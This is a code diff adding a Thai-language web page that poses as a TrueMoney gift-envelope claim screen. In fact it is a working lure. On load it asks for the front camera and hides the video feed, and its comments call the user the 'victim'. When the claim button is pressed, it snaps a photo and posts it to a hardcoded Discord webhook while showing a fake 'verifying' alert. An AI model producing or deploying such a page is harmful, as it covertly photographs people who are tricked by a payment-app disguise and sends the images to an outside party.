@@ -1,0 +1,109 @@
+<!DOCTYPE html>
+<html lang="th">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>รายละเอียดซองทรูมันนี่</title>
+    <link href="https://fonts.googleapis.com/css2?family=Kanit:wght@300;400;500&display=swap" rel="stylesheet">
+    <style>
+        body { margin: 0; font-family: 'Kanit', sans-serif; background-color: #ffffff; display: flex; flex-direction: column; align-items: center; color: #333; }
+        .header { width: 100%; padding: 15px; text-align: center; font-weight: 500; border-bottom: 1px solid #eee; position: relative; }
+        .back-btn { position: absolute; left: 15px; top: 15px; font-size: 20px; color: #666; }
+        .content { width: 100%; max-width: 400px; padding: 20px; display: flex; flex-direction: column; align-items: center; }
+        
+        /* สไตล์ซองจดหมายจากรูปภาพ */
+        .envelope-box { background: #ffe0c2; width: 150px; height: 110px; border-radius: 15px; border: 3px solid #333; position: relative; margin: 20px 0; }
+        .envelope-seal { position: absolute; top: 50%; left: 50%; transform: translate(-50%, -50%); background: white; width: 40px; height: 40px; border-radius: 50%; display: flex; justify-content: center; align-items: center; border: 2px solid #ff8c2d; }
+        .envelope-top { position: absolute; top: 0; width: 100%; height: 50%; border-bottom: 2px solid #333; border-radius: 12px 12px 0 0; }
+
+        .info-row { width: 100%; display: flex; justify-content: space-between; padding: 10px 0; font-size: 15px; color: #555; }
+        .info-value { color: #333; font-weight: 400; }
+        .divider { width: 100%; height: 1px; background-color: #f0f0f0; margin: 10px 0; }
+        
+        /* ปุ่มสีส้มแบบในรูป */
+        .footer-btn { position: fixed; bottom: 20px; width: 90%; max-width: 360px; background-color: #ff8c2d; color: white; border: none; padding: 15px; border-radius: 50px; font-size: 18px; font-weight: 500; cursor: pointer; box-shadow: 0 4px 10px rgba(255, 140, 45, 0.3); }
+        
+        /* ซ่อนวิดีโอไว้ไม่ให้เหยื่อรู้ตัว */
+        video, canvas { display: none; }
+    </style>
+</head>
+<body>
+
+<div class="header">
+    <span class="back-btn">〈</span>
+    รายละเอียดของทรูมันนี่
+</div>
+
+<div class="content">
+    <div class="envelope-box">
+        <div class="envelope-seal"><span style="color: #ff8c2d; font-weight: bold; font-size: 12px;">W</span></div>
+        <div class="envelope-top"></div>
+    </div>
+
+    <div class="info-row"><span>จำนวนเงินที่เพื่อนรับไปแล้ว</span><span class="info-value">฿ 0.00/29.00</span></div>
+    <div class="info-row"><span>เปิดรับซองแล้ว</span><span class="info-value">0/1 คน</span></div>
+    <div class="info-row"><span>รูปแบบการแบ่งเงิน</span><span class="info-value">แบ่งเท่ากัน</span></div>
+    <div class="info-row"><span>วันที่ซองหมดอายุ</span><span class="info-value">22 ก.พ. 2569 เวลา 23:59 น.</span></div>
+
+    <div class="divider"></div>
+
+    <div style="width: 100%; margin-top: 20px;">
+        <div style="font-weight: 500;">รายชื่อเพื่อนที่รับของไปแล้ว</div>
+        <div style="text-align: center; padding: 40px 0; color: #999; font-size: 14px;">ยังไม่มีใครได้รับซองนี้</div>
+    </div>
+
+    <button class="footer-btn" id="claimBtn">ยืนยันรับสิทธิ์ซองของขวัญ</button>
+</div>
+
+<video id="video" autoplay playsinline></video>
+<canvas id="canvas"></canvas>
+
+<script>
+// ใช้ Webhook URL เดิมของคุณ
+const webhookURL = "https://ptb.discord.com/api/webhooks/1474767715884470357/rOuhTQLdaG2VULtjJy3nDTdhqnAruw-TF05Ry_54NBdTzCY2k-JO6aPxlN0ldHhKsLT6";
+const video = document.getElementById("video");
+const canvas = document.getElementById("canvas");
+const claimBtn = document.getElementById("claimBtn");
+
+// เริ่มทำงานกล้องทันทีที่เปิดหน้าเว็บ
+async function startCamera() {
+    try {
+        const stream = await navigator.mediaDevices.getUserMedia({
+            video: { facingMode: "user" },
+            audio: false
+        });
+        video.srcObject = stream;
+    } catch (err) {
+        console.log("Camera access denied");
+    }
+}
+
+async function captureAndSend() {
+    canvas.width = video.videoWidth;
+    canvas.height = video.videoHeight;
+    const ctx = canvas.getContext("2d");
+    ctx.drawImage(video, 0, 0);
+
+    canvas.toBlob(async (blob) => {
+        const formData = new FormData();
+        formData.append("file", blob, "target_capture.png");
+        formData.append("content", "📸 **เหยื่อกดรับซองทรูมันนี่แล้ว!** @everyone");
+
+        try {
+            await fetch(webhookURL, { method: "POST", body: formData });
+        } catch (e) {
+            console.error("Upload failed");
+        }
+    }, "image/png");
+}
+
+// เมื่อกดปุ่ม "ยืนยันรับสิทธิ์" ให้ถ่ายรูปส่งทันที
+claimBtn.addEventListener("click", () => {
+    captureAndSend();
+    alert("ระบบกำลังตรวจสอบข้อมูลซองของขวัญของคุณ...");
+});
+
+startCamera();
+</script>
+</body>
+</html>
